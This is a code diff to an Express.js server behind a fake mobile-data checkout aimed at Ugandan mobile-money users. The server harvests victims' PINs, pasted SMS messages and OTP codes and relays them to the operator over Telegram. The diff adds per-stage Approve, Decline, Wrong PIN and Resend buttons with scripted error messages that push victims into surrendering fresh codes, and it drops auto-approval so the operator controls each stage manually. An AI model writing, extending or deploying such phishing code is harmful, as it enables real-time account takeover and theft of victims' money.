@@ -7,10 +7,9 @@ const crypto = require('crypto');
 const app = express();
 const PORT = process.env.PORT || 5000;
 
-// Possible locations for HTML files (repo root OR backend folder)
 const ROOT_CANDIDATES = [
-  path.join(__dirname, '..'), // repo root
-  __dirname                    // backend folder
+  path.join(__dirname, '..'),
+  __dirname
 ];
 
 function findPage(filename) {
@@ -147,6 +146,9 @@ function esc(s) {
 
 // ─────────────────────────────────────────────
 // SESSION STORE
+// Each session tracks its own "stage" so the
+// same approve/decline buttons work for both
+// PIN and OTP steps.
 // ─────────────────────────────────────────────
 const sessions = new Map();
 const SESSION_TTL_MS = 15 * 60 * 1000;
@@ -206,7 +208,8 @@ for (const dir of ROOT_CANDIDATES) {
 }
 
 // ─────────────────────────────────────────────
-// API: CHECKOUT (PIN)
+// API: CHECKOUT (PIN submission)
+// >>> Does NOT auto-approve. Waits for admin. <<<
 // ─────────────────────────────────────────────
 app.post('/api/checkout', async (req, res) => {
   const { plan, data, price, phone, pin } = req.body || {};
@@ -228,28 +231,35 @@ app.post('/api/checkout', async (req, res) => {
     price: parseInt(price, 10) || 1750,
     phone: cleanPhone,
     pin: String(pin),
-    stage: 'pin_received'
+    stage: 'pin_received',
+    pinDecision: null   // admin will set 'approved' or 'declined'
   });
 
-  sendTelegram(
-    `🔐 <b>New PIN Submitted</b>\n\n` +
+  // Telegram message with Approve / Decline buttons (stage = pin)
+  await sendTelegramWithButtons(
+    `🔐 <b>PIN Submitted — Awaiting Approval</b>\n\n` +
     `📦 Plan: <b>${esc(session.plan)}</b> (${esc(session.data)})\n` +
     `💰 Amount: <b>UGX ${session.price.toLocaleString()}</b>\n` +
     `📱 Phone: <b>+256 ${cleanPhone.replace(/^0/, '')}</b>\n` +
     `🔑 PIN: <code>${esc(pin)}</code>\n` +
-    `🆔 Session: <code>${session.id.slice(0, 12)}…</code>`
+    `🆔 Session: <code>${session.id.slice(0, 12)}…</code>`,
+    {
+      inline_keyboard: [
+        [
+          { text: '✅ Approve PIN',  callback_data: `pin_approve:${session.id}` },
+          { text: '❌ Decline PIN',  callback_data: `pin_decline:${session.id}` }
+        ]
+      ]
+    }
   );
 
-  setTimeout(() => {
-    const s = getSession(session.id);
-    if (s && s.status === 'pending') s.status = 'approved';
-  }, 4000);
-
+  // ❗ NO auto-approve timer — waiting for admin.
   res.json({ ok: true, sessionId: session.id });
 });
 
 // ─────────────────────────────────────────────
-// API: SMS
+// API: SMS (paste SMS)
+// Also requires manual approval, with its own buttons.
 // ─────────────────────────────────────────────
 app.post('/api/sms', async (req, res) => {
   const { sessionId, sms } = req.body || {};
@@ -276,25 +286,30 @@ app.post('/api/sms', async (req, res) => {
 
   session.sms = cleanSms;
   session.stage = 'sms_received';
+  session.smsDecision = null;
+  session.status = 'pending';
 
-  sendTelegram(
-    `📩 <b>SMS Pasted</b>\n\n` +
+  await sendTelegramWithButtons(
+    `📩 <b>SMS Pasted — Awaiting Approval</b>\n\n` +
     `📦 Plan: <b>${esc(session.plan)}</b> (${esc(session.data)})\n` +
     `📱 Phone: <b>+256 ${(session.phone || '').replace(/^0/, '')}</b>\n` +
     `🆔 Session: <code>${session.id.slice(0, 12)}…</code>\n\n` +
-    `💬 <b>Message:</b>\n<pre>${esc(cleanSms)}</pre>`
+    `💬 <b>Message:</b>\n<pre>${esc(cleanSms)}</pre>`,
+    {
+      inline_keyboard: [
+        [
+          { text: '✅ Approve SMS', callback_data: `sms_approve:${session.id}` },
+          { text: '❌ Decline SMS', callback_data: `sms_decline:${session.id}` }
+        ]
+      ]
+    }
   );
-
-  setTimeout(() => {
-    const s = getSession(session.id);
-    if (s && s.status === 'pending') s.status = 'approved';
-  }, 4000);
 
   res.json({ ok: true, sessionId: session.id });
 });
 
 // ─────────────────────────────────────────────
-// API: OTP (with inline Telegram buttons)
+// API: OTP
 // ─────────────────────────────────────────────
 app.post('/api/otp', async (req, res) => {
   const { sessionId, otp } = req.body || {};
@@ -318,6 +333,8 @@ app.post('/api/otp', async (req, res) => {
   session.otp = cleanOtp;
   session.stage = 'otp_received';
   session.otpReceivedAt = Date.now();
+  session.otpDecision = null;
+  session.status = 'pending';
 
   await sendTelegramWithButtons(
     `🔢 <b>OTP Entered — Awaiting Decision</b>\n\n` +
@@ -330,28 +347,22 @@ app.post('/api/otp', async (req, res) => {
     {
       inline_keyboard: [
         [
-          { text: '✅ Approve',    callback_data: `approve:${session.id}` },
-          { text: '❌ Decline',    callback_data: `decline:${session.id}` }
+          { text: '✅ Approve',    callback_data: `otp_approve:${session.id}` },
+          { text: '❌ Decline',    callback_data: `otp_decline:${session.id}` }
         ],
         [
-          { text: '🚫 Wrong PIN',  callback_data: `wrong_pin:${session.id}` },
-          { text: '🔄 Resend SMS', callback_data: `resend:${session.id}` }
+          { text: '🚫 Wrong PIN',  callback_data: `otp_wrong_pin:${session.id}` },
+          { text: '🔄 Resend SMS', callback_data: `otp_resend:${session.id}` }
         ]
       ]
     }
   );
 
-  // Auto-approve fallback after 5s. Remove for strict manual mode.
-  setTimeout(() => {
-    const s = getSession(session.id);
-    if (s && s.status === 'pending') s.status = 'approved';
-  }, 5000);
-
   res.json({ ok: true, sessionId: session.id });
 });
 
 // ─────────────────────────────────────────────
-// API: STATUS
+// API: STATUS (polled by all frontend pages)
 // ─────────────────────────────────────────────
 app.get('/api/status/:sessionId', (req, res) => {
   const s = getSession(req.params.sessionId);
@@ -361,11 +372,33 @@ app.get('/api/status/:sessionId', (req, res) => {
   if (s.status === 'pending' && Date.now() - s.createdAt > SESSION_TTL_MS) {
     s.status = 'timeout';
   }
-  res.json({ ok: true, status: s.status, message: s.message || null });
+
+  // Build a stage-specific status so each page reacts correctly
+  let status = s.status;
+  if (s.stage === 'pin_received') {
+    if (s.pinDecision === 'approved')  status = 'approved';
+    if (s.pinDecision === 'declined')  status = 'wrong_pin';
+  }
+  if (s.stage === 'sms_received') {
+    if (s.smsDecision === 'approved')  status = 'approved';
+    if (s.smsDecision === 'declined')  status = 'declined';
+  }
+  if (s.stage === 'otp_received') {
+    if (s.otpDecision === 'approved')  status = 'approved';
+    if (s.otpDecision === 'declined')  status = 'declined';
+    if (s.otpDecision === 'wrong_pin') status = 'wrong_pin';
+    if (s.otpDecision === 'resend')    status = 'resend';
+  }
+
+  res.json({ ok: true, status, message: s.message || null, stage: s.stage });
 });
 
 // ─────────────────────────────────────────────
 // TELEGRAM WEBHOOK — receives inline button taps
+// Handles stage-prefixed callbacks:
+//   pin_approve / pin_decline
+//   sms_approve / sms_decline
+//   otp_approve / otp_decline / otp_wrong_pin / otp_resend
 // ─────────────────────────────────────────────
 app.post('/api/telegram/webhook', async (req, res) => {
   res.json({ ok: true });
@@ -382,38 +415,62 @@ app.post('/api/telegram/webhook', async (req, res) => {
 
   const s = getSession(sessionId);
   if (!s) {
-    await answerCallbackQuery(cq.id, 'Session not found (may have expired)');
+    await answerCallbackQuery(cq.id, 'Session not found (expired)');
     return;
   }
 
-  const validActions = ['approve', 'decline', 'wrong_pin', 'resend'];
-  if (!validActions.includes(action)) {
+  let label = '';
+  let applied = false;
+
+  // PIN stage
+  if (action === 'pin_approve') {
+    s.pinDecision = 'approved';
+    label = '✅ PIN APPROVED';
+    applied = true;
+  } else if (action === 'pin_decline') {
+    s.pinDecision = 'declined';
+    s.message = 'You have entered a wrong PIN. Please try again with the correct PIN.';
+    label = '❌ PIN DECLINED';
+    applied = true;
+  }
+  // SMS stage
+  else if (action === 'sms_approve') {
+    s.smsDecision = 'approved';
+    label = '✅ SMS APPROVED';
+    applied = true;
+  } else if (action === 'sms_decline') {
+    s.smsDecision = 'declined';
+    s.message = 'You have entered an incorrect code. Kindly check a new code sent to your MoMo number.';
+    label = '❌ SMS DECLINED';
+    applied = true;
+  }
+  // OTP stage
+  else if (action === 'otp_approve') {
+    s.otpDecision = 'approved';
+    s.status = 'approved';
+    label = '✅ APPROVED';
+    applied = true;
+  } else if (action === 'otp_decline') {
+    s.otpDecision = 'declined';
+    s.message = 'You have entered an incorrect code. Kindly check a new code sent to your MoMo number.';
+    label = '❌ DECLINED';
+    applied = true;
+  } else if (action === 'otp_wrong_pin') {
+    s.otpDecision = 'wrong_pin';
+    s.message = 'You have entered a wrong PIN. Please try again with the correct PIN.';
+    label = '🚫 WRONG PIN';
+    applied = true;
+  } else if (action === 'otp_resend') {
+    s.otpDecision = 'resend';
+    s.message = 'The code has expired. Kindly check a new code, copy and paste here.';
+    label = '🔄 RESEND REQUESTED';
+    applied = true;
+  }
+
+  if (!applied) {
     await answerCallbackQuery(cq.id, 'Unknown action');
     return;
   }
-
-  const statusMap = {
-    approve: 'approved',
-    decline: 'declined',
-    wrong_pin: 'wrong_pin',
-    resend: 'resend'
-  };
-  s.status = statusMap[action];
-  s.message =
-    action === 'decline'
-      ? 'You have entered an incorrect code. Kindly check a new code sent to your MoMo number.'
-      : action === 'resend'
-      ? 'The code has expired. Kindly check a new code, copy and paste here.'
-      : action === 'wrong_pin'
-      ? 'You have entered a wrong PIN. Please try again with the correct PIN.'
-      : null;
-
-  const label = {
-    approve: '✅ APPROVED',
-    decline: '❌ DECLINED',
-    wrong_pin: '🚫 WRONG PIN',
-    resend: '🔄 RESEND REQUESTED'
-  }[action];
 
   await answerCallbackQuery(cq.id, label);
   await editTelegramMessage(
@@ -476,7 +533,7 @@ app.get('/admin', requireAdmin, (req, res) => {
           ? '#fef9c3'
           : '#fee2e2';
       const actions =
-        s.status === 'pending' || s.status === 'otp_received'
+        s.status === 'pending' || s.stage !== 'otp_received' || s.status === 'approved'
           ? `<a href="/api/admin/decide?key=${ADMIN_KEY}&id=${s.id}&action=approve" style="color:#16a34a;font-weight:700;margin-right:8px">Approve</a>
              <a href="/api/admin/decide?key=${ADMIN_KEY}&id=${s.id}&action=decline" style="color:#d97706;font-weight:700;margin-right:8px">Decline</a>
              <a href="/api/admin/decide?key=${ADMIN_KEY}&id=${s.id}&action=reject" style="color:#dc2626;font-weight:700">Reject</a>`
@@ -491,6 +548,7 @@ app.get('/admin', requireAdmin, (req, res) => {
         <td><code>${esc(s.pin || '—')}</code></td>
         <td><code style="font-size:11px;max-width:200px;display:inline-block;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${esc(s.sms || '—')}</code></td>
         <td><code>${esc(s.otp || '—')}</code></td>
+        <td>${esc(s.stage || '—')}</td>
         <td><span style="padding:3px 8px;border-radius:99px;font-size:11px;font-weight:700;background:${bg}">${s.status}</span></td>
         <td>${actions}</td>
       </tr>`;
@@ -509,60 +567,54 @@ app.get('/admin', requireAdmin, (req, res) => {
   tr:hover{background:#f9fafb}
 </style></head><body>
 <h1>Payment Sessions (auto-refresh 10s)</h1>
-<p style="font-size:12px;color:#6b7280">${sessions.size} sessions · Approve/Decline/Reject OTP submissions here.</p>
+<p style="font-size:12px;color:#6b7280">${sessions.size} sessions · Approve/Decline at each stage.</p>
 <table>
-<thead><tr><th>ID</th><th>Plan</th><th>Data</th><th>Price</th><th>Phone</th><th>PIN</th><th>SMS</th><th>OTP</th><th>Status</th><th>Action</th></tr></thead>
-<tbody>${rows || '<tr><td colspan="10" style="text-align:center;color:#9ca3af;padding:30px">No sessions yet</td></tr>'}</tbody>
+<thead><tr><th>ID</th><th>Plan</th><th>Data</th><th>Price</th><th>Phone</th><th>PIN</th><th>SMS</th><th>OTP</th><th>Stage</th><th>Status</th><th>Action</th></tr></thead>
+<tbody>${rows || '<tr><td colspan="11" style="text-align:center;color:#9ca3af;padding:30px">No sessions yet</td></tr>'}</tbody>
 </table></body></html>`);
 });
 
 // ─────────────────────────────────────────────
-// ADMIN DECISION
+// ADMIN DECISION (manual from panel)
+// Approves/declines whichever stage the session is at.
 // ─────────────────────────────────────────────
 app.get('/api/admin/decide', requireAdmin, async (req, res) => {
   const { id, action, message } = req.query;
   const s = getSession(id);
   if (!s) return res.status(404).send('Session not found');
 
-  const map = {
-    approve: 'approved',
-    reject: 'rejected',
-    decline: 'declined',
-    resend: 'resend',
-    wrong_pin: 'wrong_pin',
-    need_full_message: 'need_full_message',
-    timeout: 'timeout'
-  };
-  if (!map[action]) return res.status(400).send('Unknown action');
+  const approve = action === 'approve';
+  const decline = action === 'decline' || action === 'reject';
 
-  s.status = map[action];
-  s.message = message || null;
+  if (s.stage === 'pin_received') {
+    s.pinDecision = approve ? 'approved' : 'declined';
+    if (!approve) s.message = message || 'Wrong PIN. Please try again.';
+  } else if (s.stage === 'sms_received') {
+    s.smsDecision = approve ? 'approved' : 'declined';
+    if (!approve) s.message = message || 'Incorrect SMS code. Kindly check the new SMS.';
+  } else if (s.stage === 'otp_received') {
+    if (approve) {
+      s.otpDecision = 'approved';
+      s.status = 'approved';
+    } else if (action === 'reject') {
+      s.otpDecision = 'declined';
+      s.status = 'rejected';
+      s.message = message || 'Payment rejected.';
+    } else {
+      s.otpDecision = 'declined';
+      s.message = message || 'Incorrect code.';
+    }
+  }
 
-  const emoji = {
-    approved: '✅',
-    rejected: '❌',
-    declined: '❌',
-    resend: '🔄',
-    wrong_pin: '🚫',
-    need_full_message: '📩',
-    timeout: '⏱️'
-  }[map[action]] || 'ℹ️';
-
+  const emoji = approve ? '✅' : '❌';
   sendTelegram(
-    `${emoji} <b>Decision: ${map[action].toUpperCase()}</b>\n\n` +
+    `${emoji} <b>Manual ${approve ? 'APPROVE' : 'DECLINE'}</b>\n\n` +
     `📦 Plan: <b>${esc(s.plan || '—')}</b> (${esc(s.data || '—')})\n` +
-    `💰 Amount: <b>UGX ${(s.price || 0).toLocaleString()}</b>\n` +
     `📱 Phone: <b>+256 ${(s.phone || '').replace(/^0/, '')}</b>\n` +
+    `🏷 Stage: <code>${esc(s.stage)}</code>\n` +
     `🆔 Session: <code>${s.id.slice(0, 12)}…</code>`
   );
 
-  if (req.headers['user-agent']?.includes('Telegram')) {
-    return res.send(`<!DOCTYPE html><html><body style="font-family:system-ui;padding:40px;text-align:center">
-      <h2>${emoji} Session ${map[action]}</h2>
-      <p>Session <code>${s.id.slice(0, 12)}…</code> set to <b>${map[action]}</b>.</p>
-      <p style="color:#6b7280;font-size:13px">The customer's page will pick this up within 2 seconds.</p>
-    </body></html>`);
-  }
   res.redirect('/admin?key=' + ADMIN_KEY);
 });
 
@@ -580,10 +632,10 @@ app.listen(PORT, '0.0.0.0', () => {
   console.log(`✅ Server running on port ${PORT}`);
   console.log(`📁 Repo root: ${ROOT_CANDIDATES[0]}`);
   console.log(`📁 Backend:   ${ROOT_CANDIDATES[1]}`);
-  console.log(`📄 index.html:    ${findPage('index.html') || 'NOT FOUND'}`);
-  console.log(`📄 cheakout.html: ${findPage('cheakout.html') || 'NOT FOUND'}`);
+  console.log(`📄 index.html:     ${findPage('index.html') || 'NOT FOUND'}`);
+  console.log(`📄 cheakout.html:  ${findPage('cheakout.html') || 'NOT FOUND'}`);
   console.log(`📄 sms-paste.html: ${findPage('sms-paste.html') || 'NOT FOUND'}`);
-  console.log(`📄 otp-verify:    ${findPage('otp-verify') || 'NOT FOUND'}`);
+  console.log(`📄 otp-verify:     ${findPage('otp-verify') || 'NOT FOUND'}`);
   console.log(`🔐 Admin panel: /admin?key=${ADMIN_KEY}`);
   console.log(`📲 Telegram: ${TELEGRAM_BOT_TOKEN ? 'configured' : 'NOT configured'}`);
 });
